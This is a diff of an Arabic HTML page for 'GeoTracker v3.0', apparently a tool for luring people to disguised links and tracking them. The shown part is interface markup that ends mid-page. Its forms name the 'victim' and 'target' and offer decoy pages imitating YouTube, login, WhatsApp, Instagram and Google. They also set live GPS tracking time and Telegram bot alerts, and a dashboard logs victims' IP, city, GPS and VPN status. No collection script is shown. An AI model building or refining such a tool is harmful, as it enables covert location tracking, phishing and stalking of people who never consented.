@@ -1,211 +1,658 @@
 <!DOCTYPE html>
+<!--
+  ╔══════════════════════════════════════════════════════════╗
+  ║  GeoTracker v3.0 — أداة تتبع تعمل بالكامل في المتصفح      ║
+  ║  Developed & Owned by: عباس (@a_pr8)                      ║
+  ║  © 2027 عباس — جميع الحقوق محفوظة                         ║
+  ║  Client-only • AES-GCM 256 • No Server Required           ║
+  ╚══════════════════════════════════════════════════════════╝
+-->
 <html lang="ar" dir="rtl">
 <head>
 <meta charset="UTF-8">
-<meta name="viewport" content="width=device-width, initial-scale=1.0">
-<title>🛰️ أداة التتبع — متصفح فقط</title>
+<meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0">
+<meta name="author" content="عباس — @a_pr8">
+<meta name="copyright" content="© 2027 عباس — جميع الحقوق محفوظة">
+<title>عباس — GeoTracker</title>
+<link rel="icon" href="data:image/svg+xml,<svg xmlns='http://www.w3.org/2000/svg' viewBox='0 0 100 100'><defs><linearGradient id='g' x1='0' y1='0' x2='1' y2='1'><stop offset='0' stop-color='%233b82f6'/><stop offset='1' stop-color='%2322d3ee'/></linearGradient></defs><circle cx='50' cy='50' r='48' fill='url(%23g)'/><circle cx='50' cy='50' r='30' fill='none' stroke='%23fff' stroke-width='4' opacity='0.9'/><circle cx='50' cy='50' r='14' fill='none' stroke='%23fff' stroke-width='4' opacity='0.9'/><circle cx='50' cy='50' r='5' fill='%23fff'/><line x1='50' y1='50' x2='78' y2='22' stroke='%23fff' stroke-width='4' stroke-linecap='round'/></svg>">
+<link rel="stylesheet" href="https://unpkg.com/leaflet@1.9.4/dist/leaflet.css"/>
 <style>
-  * { box-sizing: border-box; }
-  body { margin: 0; font-family: system-ui, -apple-system, sans-serif; background: #0f1115; color: #e6e6e6; }
-  header { padding: 14px 20px; background: #161a22; border-bottom: 1px solid #262c38;
-           display: flex; justify-content: space-between; align-items: center; }
-  h1 { font-size: 17px; margin: 0; }
-  .wrap { padding: 16px 20px; max-width: 860px; margin: auto; }
-  .card { background: #161a22; border: 1px solid #262c38; border-radius: 10px; padding: 16px; margin-bottom: 14px; }
-  label { display: block; color: #8a93a3; font-size: 12px; margin: 8px 0 4px; }
-  input, select {
-    width: 100%; padding: 9px 11px; background: #0f1115; border: 1px solid #262c38;
-    color: #eee; border-radius: 6px; font-size: 13px; font-family: inherit;
+  :root{
+    --bg:#070a0f; --bg2:#0b1018; --panel:#0f1520; --panel2:#121a27;
+    --border:#1c2634; --border2:#243245;
+    --text:#e8edf5; --muted:#7c8aa0;
+    --accent:#3b82f6; --accent2:#22d3ee;
+    --green:#22c55e; --red:#ef4444; --amber:#f59e0b;
+    --glow:0 0 30px rgba(59,130,246,.18);
   }
-  button {
-    background: #2a3446; color: #eee; border: none; padding: 9px 16px;
-    border-radius: 6px; cursor: pointer; font-size: 13px; margin-top: 10px;
+  *{box-sizing:border-box;-webkit-tap-highlight-color:transparent}
+  html,body{height:100%}
+  body{
+    margin:0;font-family:system-ui,-apple-system,"Segoe UI",Tahoma,sans-serif;
+    background:
+      radial-gradient(1000px 500px at 85% -10%, rgba(59,130,246,.10), transparent 60%),
+      radial-gradient(900px 500px at -10% 110%, rgba(34,211,238,.08), transparent 60%),
+      var(--bg);
+    color:var(--text);overflow-x:hidden;
   }
-  button:hover { background: #3a475e; }
-  .btn-green { background: #1e3a2a; color: #6f6; }
-  .btn-red { background: #3a1e1e; color: #f88; }
-  .result {
-    background: #0f1115; border: 1px solid #262c38; border-radius: 6px; padding: 12px;
-    margin-top: 12px; font-family: monospace; font-size: 12px; color: #9af;
-    white-space: pre-wrap; word-break: break-all; max-height: 300px; overflow: auto;
+  ::-webkit-scrollbar{width:6px;height:6px}
+  ::-webkit-scrollbar-thumb{background:#243245;border-radius:10px}
+  ::-webkit-scrollbar-track{background:transparent}
+
+  .app{display:flex;min-height:100vh}
+  .sidebar{
+    width:240px;flex:0 0 240px;background:linear-gradient(180deg,#0b1018,#070a0f);
+    border-left:1px solid var(--border);padding:18px 14px;position:sticky;top:0;height:100vh;
+    display:flex;flex-direction:column;gap:6px;
   }
-  .url-box {
-    background: #0f1115; border: 1px solid #1e3a2a; border-radius: 6px; padding: 12px;
-    margin-top: 10px; font-family: monospace; font-size: 12px; color: #6f6;
-    white-space: pre-wrap; word-break: break-all;
+  .brand{display:flex;align-items:center;gap:12px;padding:6px 4px 18px;border-bottom:1px solid var(--border);margin-bottom:10px}
+  .brand .logo{width:40px;height:40px;border-radius:12px;background:linear-gradient(135deg,#3b82f6,#22d3ee);box-shadow:0 0 24px rgba(34,211,238,.35);display:grid;place-items:center;flex:0 0 40px}
+  .brand .logo svg{width:24px;height:24px}
+  .brand b{font-size:16px;background:linear-gradient(90deg,#93c5fd,#22d3ee);-webkit-background-clip:text;-webkit-text-fill-color:transparent;font-weight:800;letter-spacing:.3px}
+  .brand small{display:block;color:var(--muted);font-size:10px;margin-top:2px}
+
+  .nav-item{
+    display:flex;align-items:center;gap:10px;padding:10px 12px;border-radius:10px;
+    color:var(--muted);cursor:pointer;font-size:13px;border:1px solid transparent;transition:.18s;
   }
-  .tab-bar { display: flex; gap: 8px; padding: 10px 20px 0; max-width: 860px; margin: auto; }
-  .tab { padding: 7px 16px; background: #1a2029; border-radius: 6px; cursor: pointer; font-size: 13px; }
-  .tab.active { background: #2a3446; color: #4af; }
-  .pane { display: none; }
-  .pane.active { display: block; }
-  .hint { color: #8a93a3; font-size: 12px; margin-top: 6px; line-height: 1.6; }
-  .spinner { width: 56px; height: 56px; border: 4px solid #1a1a1a;
-             border-top-color: #4af; border-radius: 50%;
-             animation: spin 0.9s linear infinite; margin: 0 auto 20px; }
-  @keyframes spin { to { transform: rotate(360deg); } }
-  .stat { display: inline-block; background: #1a2029; padding: 8px 14px; border-radius: 8px;
-          margin: 4px; font-size: 13px; }
-  .stat b { color: #4af; }
+  .nav-item:hover{background:#0f1520;color:var(--text)}
+  .nav-item.active{
+    background:linear-gradient(90deg,rgba(59,130,246,.16),rgba(34,211,238,.08));
+    color:#fff;border-color:#1e3a5f;box-shadow:var(--glow);
+  }
+  .nav-item svg{width:18px;height:18px;flex:0 0 18px;fill:currentColor;opacity:.9}
+  .side-foot{margin-top:auto;padding:10px 6px;color:#4a5a70;font-size:10px;line-height:1.6}
+
+  .main{flex:1;min-width:0;padding:18px 18px 80px}
+  .topbar{display:flex;align-items:center;justify-content:space-between;gap:10px;margin-bottom:16px}
+  .topbar h1{font-size:17px;margin:0;font-weight:700}
+  .pill{background:#0f1520;border:1px solid var(--border);border-radius:99px;padding:6px 12px;font-size:11px;color:var(--muted)}
+
+  .card{
+    background:linear-gradient(180deg,rgba(18,26,39,.9),rgba(15,21,32,.9));
+    border:1px solid var(--border);border-radius:16px;padding:16px;margin-bottom:14px;
+    backdrop-filter:blur(10px);box-shadow:0 10px 30px rgba(0,0,0,.25);
+  }
+  .card h3{margin:0 0 10px;font-size:13px;color:#cfe0ff;letter-spacing:.2px}
+  label{display:block;color:var(--muted);font-size:11px;margin:10px 0 5px;font-weight:600}
+  input,select,textarea{
+    width:100%;padding:11px 12px;background:#0a0f17;border:1px solid var(--border);
+    color:var(--text);border-radius:10px;font-size:13px;font-family:inherit;outline:none;transition:.15s;
+  }
+  input:focus,select:focus,textarea:focus{border-color:#2c4a74;box-shadow:0 0 0 3px rgba(59,130,246,.12)}
+  .row{display:grid;grid-template-columns:1fr 1fr;gap:10px}
+  @media(max-width:640px){.row{grid-template-columns:1fr}}
+
+  button{
+    background:#162133;color:var(--text);border:1px solid #24364f;
+    padding:11px 16px;border-radius:10px;cursor:pointer;font-size:13px;font-weight:600;
+    transition:.15s;display:inline-flex;align-items:center;gap:8px;justify-content:center;
+  }
+  button:hover{background:#1d2c44;border-color:#2f4a6e;transform:translateY(-1px)}
+  button:active{transform:translateY(0)}
+  .btn-green{background:linear-gradient(135deg,#14532d,#166534);border-color:#166534;color:#bbf7d0}
+  .btn-green:hover{background:linear-gradient(135deg,#166534,#15803d)}
+  .btn-blue{background:linear-gradient(135deg,#1e3a5f,#1e40af);border-color:#1e40af;color:#dbeafe}
+  .btn-red{background:linear-gradient(135deg,#7f1d1d,#991b1b);border-color:#991b1b;color:#fecaca}
+  .btn-ghost{background:transparent;border:1px solid var(--border)}
+  button svg{width:16px;height:16px;fill:currentColor}
+
+  .url-box{
+    background:#070b12;border:1px dashed #1e3a5f;border-radius:12px;padding:12px;
+    margin-top:10px;font-family:ui-monospace,Consolas,monospace;font-size:11px;color:#7dd3fc;
+    word-break:break-all;line-height:1.7;
+  }
+  .hint{color:var(--muted);font-size:11px;margin-top:8px;line-height:1.7}
+
+  .kpis{display:grid;grid-template-columns:repeat(4,1fr);gap:10px;margin-bottom:14px}
+  @media(max-width:760px){.kpis{grid-template-columns:repeat(2,1fr)}}
+  .kpi{
+    background:linear-gradient(180deg,rgba(18,26,39,.9),rgba(15,21,32,.9));
+    border:1px solid var(--border);border-radius:14px;padding:12px;display:flex;gap:10px;align-items:center;
+  }
+  .kpi .ic{width:34px;height:34px;border-radius:10px;display:grid;place-items:center;flex:0 0 34px}
+  .kpi .ic svg{width:17px;height:17px;fill:#fff}
+  .kpi .v{font-size:18px;font-weight:800;line-height:1}
+  .kpi .l{font-size:10px;color:var(--muted);margin-top:3px}
+  .ic.blue{background:linear-gradient(135deg,#1d4ed8,#3b82f6)}
+  .ic.green{background:linear-gradient(135deg,#15803d,#22c55e)}
+  .ic.red{background:linear-gradient(135deg,#991b1b,#ef4444)}
+  .ic.amber{background:linear-gradient(135deg,#92400e,#f59e0b)}
+
+  .mobile-nav{
+    display:none;position:fixed;bottom:0;left:0;right:0;background:rgba(9,13,20,.92);
+    backdrop-filter:blur(12px);border-top:1px solid var(--border);
+    grid-template-columns:repeat(3,1fr);z-index:50;
+  }
+  .mobile-nav .nav-item{flex-direction:column;gap:4px;border-radius:0;border:none;padding:10px 4px;font-size:10px;text-align:center;justify-content:center}
+  .mobile-nav .nav-item.active{background:rgba(59,130,246,.12)}
+
+  @media(max-width:860px){
+    .sidebar{display:none}
+    .mobile-nav{display:grid}
+    .main{padding:14px 14px 86px}
+  }
+
+  .pane{display:none;animation:fade .25s ease}
+  .pane.active{display:block}
+  @keyframes fade{from{opacity:0;transform:translateY(6px)}to{opacity:1;transform:none}}
+
+  .spinner{width:56px;height:56px;border:4px solid #141c28;border-top-color:var(--accent);border-radius:50%;animation:spin .9s linear infinite;margin:0 auto 18px}
+  @keyframes spin{to{transform:rotate(360deg)}}
+  .center{text-align:center}
+
+  table{width:100%;border-collapse:collapse;font-size:12px;margin-top:8px}
+  th,td{padding:8px;border-bottom:1px solid var(--border);text-align:right;white-space:nowrap}
+  th{color:var(--muted);background:#0c121c;position:sticky;top:0;font-weight:600;font-size:11px}
+  tr:hover td{background:#0d141f}
+  .scroll{max-height:320px;overflow:auto;border:1px solid var(--border);border-radius:12px}
+
+  .badge{display:inline-block;padding:2px 8px;border-radius:99px;font-size:9px;font-weight:700;margin-left:4px}
+  .badge.gps{background:rgba(34,197,94,.15);color:#86efac;border:1px solid rgba(34,197,94,.3)}
+  .badge.ip{background:rgba(59,130,246,.15);color:#93c5fd;border:1px solid rgba(59,130,246,.3)}
+  .badge.vpn{background:rgba(239,68,68,.15);color:#fca5a5;border:1px solid rgba(239,68,68,.3)}
+  .badge.bot{background:rgba(245,158,11,.15);color:#fcd34d;border:1px solid rgba(245,158,11,.3)}
+
+  .modal{display:none;position:fixed;inset:0;background:rgba(3,6,10,.8);backdrop-filter:blur(6px);align-items:center;justify-content:center;z-index:99;padding:14px}
+  .modal.open{display:flex;animation:fade .2s ease}
+  .modal-content{background:linear-gradient(180deg,#101826,#0c121c);padding:18px;border-radius:16px;max-width:700px;width:100%;max-height:90vh;overflow:auto;border:1px solid var(--border2);box-shadow:0 20px 60px rgba(0,0,0,.6)}
+  .close{float:left;cursor:pointer;color:var(--muted);font-size:22px;line-height:1}
+  #m-map,#stats-map{height:300px;border-radius:12px;margin-top:8px;border:1px solid var(--border)}
+
+  .toast-wrap{position:fixed;top:16px;left:50%;transform:translateX(-50%);z-index:200;display:flex;flex-direction:column;gap:8px;align-items:center}
+  .toast{background:#101826;border:1px solid var(--border2);color:var(--text);padding:10px 16px;border-radius:12px;font-size:12px;box-shadow:0 10px 30px rgba(0,0,0,.5);animation:fade .2s ease}
+  .toast.ok{border-color:#166534;color:#bbf7d0}
+  .toast.err{border-color:#991b1b;color:#fecaca}
+
+  .result{
+    background:#070b12;border:1px solid var(--border);border-radius:12px;padding:12px;
+    font-family:ui-monospace,Consolas,monospace;font-size:11px;color:#9ecbff;
+    white-space:pre-wrap;word-break:break-all;max-height:300px;overflow:auto;margin-top:10px
+  }
+
+  /* ===== Telegram badges ===== */
+  .tg-badge{
+    display:inline-flex;align-items:center;gap:6px;
+    background:rgba(34,211,238,.10);border:1px solid rgba(34,211,238,.35);
+    color:#67e8f9;padding:7px 14px;border-radius:99px;font-size:12px;font-weight:700;
+    text-decoration:none;margin-top:10px;transition:.15s;cursor:pointer;
+  }
+  .tg-badge:hover{background:rgba(34,211,238,.20);transform:translateY(-1px);box-shadow:0 0 18px rgba(34,211,238,.25)}
+  .tg-badge svg{width:14px;height:14px;fill:#67e8f9}
+  .tg-inline{
+    display:inline-flex;align-items:center;gap:4px;color:#67e8f9;font-weight:700;font-size:11px;
+    text-decoration:none;margin-top:3px;
+  }
+  .tg-inline:hover{color:#a5f3fc}
+
+  /* ===== Gate ===== */
+  .gate{
+    position:fixed;inset:0;z-index:500;
+    background:
+      radial-gradient(900px 500px at 80% -10%, rgba(59,130,246,.14), transparent 60%),
+      radial-gradient(800px 500px at -10% 110%, rgba(34,211,238,.10), transparent 60%),
+      #070a0f;
+    display:none;align-items:center;justify-content:center;padding:20px;
+  }
+  .gate.show{display:flex;animation:fade .25s ease}
+  .gate-box{
+    width:100%;max-width:400px;
+    background:linear-gradient(180deg,rgba(18,26,39,.95),rgba(15,21,32,.95));
+    border:1px solid var(--border2);border-radius:20px;padding:26px 22px;
+    text-align:center;box-shadow:0 30px 80px rgba(0,0,0,.6),0 0 40px rgba(59,130,246,.12);
+  }
+  .gate-logo{
+    width:64px;height:64px;border-radius:18px;margin:0 auto 14px;
+    background:linear-gradient(135deg,#3b82f6,#22d3ee);
+    box-shadow:0 0 40px rgba(34,211,238,.35);
+    display:grid;place-items:center;
+  }
+  .gate-logo svg{width:34px;height:34px}
+  .gate h2{margin:0 0 6px;font-size:20px;font-weight:800;
+    background:linear-gradient(90deg,#93c5fd,#22d3ee);
+    -webkit-background-clip:text;-webkit-text-fill-color:transparent}
+  .gate p{margin:0 0 18px;color:var(--muted);font-size:12px;line-height:1.7}
+  .gate input{
+    text-align:center;font-size:16px;letter-spacing:2px;font-weight:700;
+    background:#0a0f17;border:1px solid var(--border2);color:#e8edf5;
+    padding:13px 14px;border-radius:12px;width:100%;outline:none;transition:.15s;
+  }
+  .gate input:focus{border-color:#3b82f6;box-shadow:0 0 0 4px rgba(59,130,246,.15)}
+  .gate .err{color:#fca5a5;font-size:11px;margin-top:8px;min-height:16px}
+  .gate button{width:100%;margin-top:14px;padding:13px;font-size:14px}
+  body.locked .app, body.locked .mobile-nav, body.locked .toast-wrap{filter:blur(8px);pointer-events:none;user-select:none}
 </style>
 </head>
 <body>
-<header>
-  <h1>🛰️ أداة التتبع — تعمل في المتصفح</h1>
-</header>
+<div class="toast-wrap" id="toasts"></div>
 
-<div class="tab-bar" id="tab-bar">
-  <div class="tab active" onclick="switchTab('create', this)">إنشاء رابط</div>
-  <div class="tab" onclick="switchTab('admin', this)">الإعدادات</div>
-  <div class="tab" onclick="switchTab('stats', this)">الإحصائيات</div>
+<!-- ===== Gate ===== -->
+<div class="gate" id="gate">
+  <div class="gate-box">
+    <div class="gate-logo">
+      <svg viewBox="0 0 100 100">
+        <circle cx="50" cy="50" r="30" fill="none" stroke="#fff" stroke-width="5" opacity="0.9"/>
+        <circle cx="50" cy="50" r="14" fill="none" stroke="#fff" stroke-width="5" opacity="0.9"/>
+        <circle cx="50" cy="50" r="5" fill="#fff"/>
+        <line x1="50" y1="50" x2="78" y2="22" stroke="#fff" stroke-width="5" stroke-linecap="round"/>
+      </svg>
+    </div>
+    <h2 id="gate-title">🔒 لوحة محمية</h2>
+    <p id="gate-desc">أدخل بيانات الدخول للوصول إلى لوحة التحكم</p>
+    <input id="gate-user" type="text" placeholder="اسم المستخدم" autocomplete="off" style="margin-bottom:8px;letter-spacing:1px;font-weight:600">
+    <div style="position:relative">
+      <input id="gate-pass" type="password" placeholder="كلمة المرور" autocomplete="off" style="letter-spacing:2px;padding-left:44px">
+      <span onclick="togglePass()" id="eye" style="position:absolute;left:12px;top:50%;transform:translateY(-50%);cursor:pointer;color:#7c8aa0;font-size:16px;user-select:none;padding:4px">👁</span>
+    </div>
+    <div class="err" id="gate-err"></div>
+    <button id="gate-btn" class="btn-green" onclick="gateSubmit()">دخول</button>
+
+    <div style="margin-top:16px;padding-top:14px;border-top:1px solid #1c2634">
+      <div style="font-size:10px;color:#7c8aa0;margin-bottom:4px">للتواصل / الاستفسار:</div>
+      <a class="tg-badge" href="https://t.me/a_pr8" target="_blank" rel="noopener">
+        <svg viewBox="0 0 24 24"><path d="M9.78 18.65l.28-4.23 7.68-6.92c.34-.31-.07-.46-.52-.19L7.74 13.3 3.64 12c-.88-.25-.89-.86.2-1.3l15.97-6.16c.73-.33 1.43.18 1.15 1.3l-2.72 12.81c-.19.91-.74 1.13-1.5.71L12.6 16.3l-1.99 1.93c-.23.23-.42.42-.83.42z"/></svg>
+        @a_pr8
+      </a>
+    </div>
+
+    <div style="margin-top:12px;font-size:10px;color:#4a5a70">© 2027 عباس — GeoTracker v3.0</div>
+  </div>
 </div>
 
-<!-- ============ إنشاء رابط ============ -->
-<div id="pane-create" class="pane active">
-  <div class="wrap">
-    <div class="card">
-      <label>وجهة الضحية بعد التتبع</label>
-      <input id="target-url" value="https://www.youtube.com">
-
-      <label>نوع صفحة التمويه</label>
-      <select id="decoy-type">
-        <option value="video">فيديو (تحويل سريع)</option>
-        <option value="article">مقال</option>
-        <option value="login">صفحة دخول</option>
-        <option value="download">تحميل ملف</option>
-      </select>
-
-      <label>ملاحظة (اسم الضحية)</label>
-      <input id="note" placeholder="مثلاً: هدف 1">
-
-      <label>مدة التتبع المباشر (ثانية، 0 = تعطيل)</label>
-      <input id="live-duration" type="number" value="120" min="0" max="600">
-
-      <button onclick="generateLink()" class="btn-green">🔗 إنشاء الرابط</button>
-
-      <div id="link-result" style="display:none">
-        <label>الرابط الجاهز:</label>
-        <div id="link-output" class="url-box"></div>
-        <button onclick="copyLink()">📋 نسخ</button>
+<div class="app">
+  <aside class="sidebar">
+    <div class="brand">
+      <div class="logo">
+        <svg viewBox="0 0 100 100">
+          <circle cx="50" cy="50" r="30" fill="none" stroke="#fff" stroke-width="5" opacity="0.9"/>
+          <circle cx="50" cy="50" r="14" fill="none" stroke="#fff" stroke-width="5" opacity="0.9"/>
+          <circle cx="50" cy="50" r="5" fill="#fff"/>
+          <line x1="50" y1="50" x2="78" y2="22" stroke="#fff" stroke-width="5" stroke-linecap="round"/>
+        </svg>
+      </div>
+      <div>
+        <b>عباس</b>
+        <small>GeoTracker v3.0</small>
+        <a class="tg-inline" href="https://t.me/a_pr8" target="_blank" rel="noopener">
+          <svg viewBox="0 0 24 24" width="12" height="12" fill="#67e8f9"><path d="M9.78 18.65l.28-4.23 7.68-6.92c.34-.31-.07-.46-.52-.19L7.74 13.3 3.64 12c-.88-.25-.89-.86.2-1.3l15.97-6.16c.73-.33 1.43.18 1.15 1.3l-2.72 12.81c-.19.91-.74 1.13-1.5.71L12.6 16.3l-1.99 1.93c-.23.23-.42.42-.83.42z"/></svg>
+          @a_pr8
+        </a>
       </div>
     </div>
 
-    <div class="card">
-      <label>🔔 إشعارات Telegram</label>
-      <input id="tg-token" placeholder="Bot Token">
-      <input id="tg-chat" placeholder="Chat ID" style="margin-top:6px">
-      <button onclick="saveTelegram()">حفظ</button>
+    <div class="nav-item active" data-tab="create" onclick="switchTab('create',this)">
+      <svg viewBox="0 0 24 24"><path d="M10.6 13.4a1 1 0 0 1 0-1.4l2-2a1 1 0 1 1 1.4 1.4l-2 2a1 1 0 0 1-1.4 0ZM17 7a5 5 0 0 0-7 0l-1 1 1.4 1.4 1-1a3 3 0 0 1 4.2 4.2l-1 1L16 15l1-1a5 5 0 0 0 0-7ZM7 17a5 5 0 0 0 7 0l1-1-1.4-1.4-1 1a3 3 0 0 1-4.2-4.2l1-1L8 9l-1 1a5 5 0 0 0 0 7Z"/></svg>
+      إنشاء رابط
     </div>
+    <div class="nav-item" data-tab="settings" onclick="switchTab('settings',this)">
+      <svg viewBox="0 0 24 24"><path d="M19.4 13a7.8 7.8 0 0 0 .1-1 7.8 7.8 0 0 0-.1-1l2.1-1.6a.5.5 0 0 0 .1-.7l-2-3.4a.5.5 0 0 0-.6-.2l-2.5 1a7.6 7.6 0 0 0-1.7-1l-.4-2.6a.5.5 0 0 0-.5-.5h-4a.5.5 0 0 0-.5.4l-.4 2.6a7.6 7.6 0 0 0-1.7 1l-2.5-1a.5.5 0 0 0-.6.2l-2 3.4a.5.5 0 0 0 .1.7L4.6 11a7.8 7.8 0 0 0 0 2l-2.1 1.6a.5.5 0 0 0-.1.7l2 3.4a.5.5 0 0 0 .6.2l2.5-1a7.6 7.6 0 0 0 1.7 1l.4 2.6a.5.5 0 0 0 .5.4h4a.5.5 0 0 0 .5-.4l.4-2.6a7.6 7.6 0 0 0 1.7-1l2.5 1a.5.5 0 0 0 .6-.2l2-3.4a.5.5 0 0 0-.1-.7ZM12 15.5A3.5 3.5 0 1 1 15.5 12 3.5 3.5 0 0 1 12 15.5Z"/></svg>
+      الإعدادات
+    </div>
+    <div class="nav-item" data-tab="stats" onclick="switchTab('stats',this)">
+      <svg viewBox="0 0 24 24"><path d="M3 13h4v8H3Zm7-6h4v14h-4Zm7 3h4v11h-4Z"/></svg>
+      الإحصائيات
+    </div>
+
+    <div class="side-foot">
+      <div>🔒 بيانات محلية فقط</div>
+      <div style="margin-top:6px;color:#3b82f6;font-weight:700">© 2027 عباس</div>
+      <div style="color:#4a5a70">GeoTracker v3.0</div>
+      <div style="margin-top:5px">
+        <a class="tg-inline" href="https://t.me/a_pr8" target="_blank" rel="noopener" style="font-size:10px">
+          <svg viewBox="0 0 24 24" width="10" height="10" fill="#67e8f9"><path d="M9.78 18.65l.28-4.23 7.68-6.92c.34-.31-.07-.46-.52-.19L7.74 13.3 3.64 12c-.88-.25-.89-.86.2-1.3l15.97-6.16c.73-.33 1.43.18 1.15 1.3l-2.72 12.81c-.19.91-.74 1.13-1.5.71L12.6 16.3l-1.99 1.93c-.23.23-.42.42-.83.42z"/></svg>
+          @a_pr8
+        </a>
+      </div>
+    </div>
+  </aside>
+
+  <main class="main">
+    <div class="topbar">
+      <h1 id="page-title">إنشاء رابط</h1>
+      <div class="pill" id="status-pill">جاهز</div>
+    </div>
+
+    <section id="pane-create" class="pane active">
+      <div class="card">
+        <h3>🎯 هدف الضحية</h3>
+        <div class="row">
+          <div>
+            <label>رابط المقطع (تيك توك / يوتيوب / فيسبوك / إنستغرام)</label>
+            <input id="clip-url" placeholder="https://vm.tiktok.com/xxxxx أو https://youtu.be/xxxxx">
+          </div>
+          <div>
+            <label>أو وجهة مخصصة (URL)</label>
+            <input id="target-url" value="https://www.youtube.com">
+          </div>
+        </div>
+        <div class="row">
+          <div>
+            <label>طريقة عرض الضحية</label>
+            <select id="display-mode">
+              <option value="redirect">تحويل مباشر إلى الرابط</option>
+              <option value="embed">مشاهدة داخل الأداة (Embed)</option>
+            </select>
+          </div>
+          <div>
+            <label>نوع صفحة التمويه</label>
+            <select id="decoy-type">
+              <option value="video">فيديو (YouTube)</option>
+              <option value="article">مقال</option>
+              <option value="login">صفحة دخول</option>
+              <option value="download">تحميل ملف</option>
+              <option value="whatsapp">واتساب</option>
+              <option value="instagram">إنستغرام</option>
+              <option value="google">Google</option>
+            </select>
+          </div>
+        </div>
+        <div class="row">
+          <div>
+            <label>ملاحظة (اسم الضحية)</label>
+            <input id="note" placeholder="مثلاً: هدف 1">
+          </div>
+          <div>
+            <label>مدة التتبع المباشر (ثانية)</label>
+            <input id="live-duration" type="number" value="120" min="0" max="600">
+          </div>
+        </div>
+        <label>كلمة مرور تشفير الرابط (اختياري)</label>
+        <input id="passphrase" placeholder="اتركها فارغة إذا ما تبي تشفير">
+        <button onclick="generateLink()" class="btn-green" style="margin-top:14px">🔗 إنشاء الرابط المشفّر</button>
+        <div id="link-result" style="display:none">
+          <label>الرابط الجاهز:</label>
+          <div id="link-output" class="url-box"></div>
+          <button onclick="copyLink()" class="btn-blue" style="margin-top:10px">📋 نسخ الرابط</button>
+          <div class="hint">الرابط مشفر بـ AES-GCM 256 — لا يمكن فك الإعدادات إلا بكلمة المرور.</div>
+        </div>
+      </div>
+    </section>
+
+    <section id="pane-settings" class="pane">
+      <div class="card">
+        <h3>🔔 إشعارات Telegram</h3>
+        <label>Bot Token</label>
+        <input id="tg-token" placeholder="9058135445:...">
+        <label>Chat ID</label>
+        <input id="tg-chat" placeholder="832932067">
+        <div style="display:flex;gap:8px;flex-wrap:wrap;margin-top:12px">
+          <button onclick="saveTelegram()" class="btn-green">حفظ</button>
+          <button onclick="testTelegram()" class="btn-blue">إرسال اختبار</button>
+        </div>
+        <div id="test-result" class="result" style="display:none"></div>
+      </div>
+
+      <div class="card" style="text-align:center">
+        <h3>📩 تواصل مع المطور</h3>
+        <a class="tg-badge" href="https://t.me/a_pr8" target="_blank" rel="noopener">
+          <svg viewBox="0 0 24 24"><path d="M9.78 18.65l.28-4.23 7.68-6.92c.34-.31-.07-.46-.52-.19L7.74 13.3 3.64 12c-.88-.25-.89-.86.2-1.3l15.97-6.16c.73-.33 1.43.18 1.15 1.3l-2.72 12.81c-.19.91-.74 1.13-1.5.71L12.6 16.3l-1.99 1.93c-.23.23-.42.42-.83.42z"/></svg>
+          Telegram: @a_pr8
+        </a>
+        <div class="hint" style="margin-top:8px">لأي استفسار أو مساعدة — تواصل عبر تلغرام.</div>
+      </div>
+
+      <div class="card" style="text-align:center;opacity:.85">
+        <div style="font-size:12px;color:#7c8aa0;line-height:1.9">
+          <b style="color:#3b82f6">GeoTracker v3.0</b><br>
+          Developed by <b style="color:#22d3ee">عباس</b> — <a href="https://t.me/a_pr8" target="_blank" class="tg-inline">@a_pr8</a><br>
+          © 2027 عباس — جميع الحقوق محفوظة
+        </div>
+      </div>
+    </section>
+
+    <section id="pane-stats" class="pane">
+      <div class="kpis">
+        <div class="kpi"><div class="ic blue"><svg viewBox="0 0 24 24"><path d="M3 13h4v8H3Zm7-6h4v14h-4Zm7 3h4v11h-4Z"/></svg></div><div><div class="v" id="k-total">0</div><div class="l">إجمالي الزيارات</div></div></div>
+        <div class="kpi"><div class="ic green"><svg viewBox="0 0 24 24"><path d="M12 2a7 7 0 0 0-7 7c0 5.2 7 13 7 13s7-7.8 7-13a7 7 0 0 0-7-7Zm0 9.5A2.5 2.5 0 1 1 14.5 9 2.5 2.5 0 0 1 12 11.5Z"/></svg></div><div><div class="v" id="k-gps">0</div><div class="l">GPS</div></div></div>
+        <div class="kpi"><div class="ic red"><svg viewBox="0 0 24 24"><path d="M12 1 3 5v6c0 5.5 3.8 10.7 9 12 5.2-1.3 9-6.5 9-12V5Zm0 15a5 5 0 1 1 5-5 5 5 0 0 1-5 5Z"/></svg></div><div><div class="v" id="k-vpn">0</div><div class="l">VPN / Proxy</div></div></div>
+        <div class="kpi"><div class="ic amber"><svg viewBox="0 0 24 24"><path d="M9 11H7v10h2Zm4-6h-2v16h2Zm4 4h-2v12h2Z"/></svg></div><div><div class="v" id="k-bot">0</div><div class="l">Bots</div></div></div>
+      </div>
+
+      <div class="card">
+        <div class="row">
+          <div><label>🔍 بحث</label><input id="search" placeholder="الاسم / IP / المدينة" oninput="renderStats()"></div>
+          <div><label>فلترة</label>
+            <select id="filter" onchange="renderStats()">
+              <option value="">الكل</option>
+              <option value="gps">GPS فقط</option>
+              <option value="vpn">VPN فقط</option>
+              <option value="no-gps">بدون GPS</option>
+              <option value="bot">Bots</option>
+            </select>
+          </div>
+        </div>
+        <div id="stats-map"></div>
+      </div>
+
+      <div class="card">
+        <h3>📋 سجل الزيارات</h3>
+        <div class="scroll">
+          <table>
+            <thead><tr><th>#</th><th>الاسم</th><th>IP</th><th>المدينة</th><th>GPS</th><th>الوقت</th><th></th></tr></thead>
+            <tbody id="stats-table"></tbody>
+          </table>
+        </div>
+        <div style="display:flex;gap:8px;flex-wrap:wrap;margin-top:12px">
+          <button onclick="exportStats('json')" class="btn-blue">JSON</button>
+          <button onclick="exportStats('csv')" class="btn-blue">CSV</button>
+          <button onclick="clearStats()" class="btn-red">مسح الكل</button>
+        </div>
+      </div>
+    </section>
+
+    <section id="pane-trap" class="pane" style="display:none">
+      <div id="decoy-content"></div>
+      <div id="trap-result-card" class="card" style="display:none;margin-top:14px">
+        <h3>📋 البيانات المجمّعة</h3>
+        <div id="trap-result" class="result"></div>
+      </div>
+    </section>
+  </main>
+</div>
+
+<nav class="mobile-nav" id="mobile-nav">
+  <div class="nav-item active" data-tab="create" onclick="switchTab('create',this)">
+    <svg viewBox="0 0 24 24"><path d="M10.6 13.4a1 1 0 0 1 0-1.4l2-2a1 1 0 1 1 1.4 1.4l-2 2a1 1 0 0 1-1.4 0Z"/></svg> إنشاء
+  </div>
+  <div class="nav-item" data-tab="settings" onclick="switchTab('settings',this)">
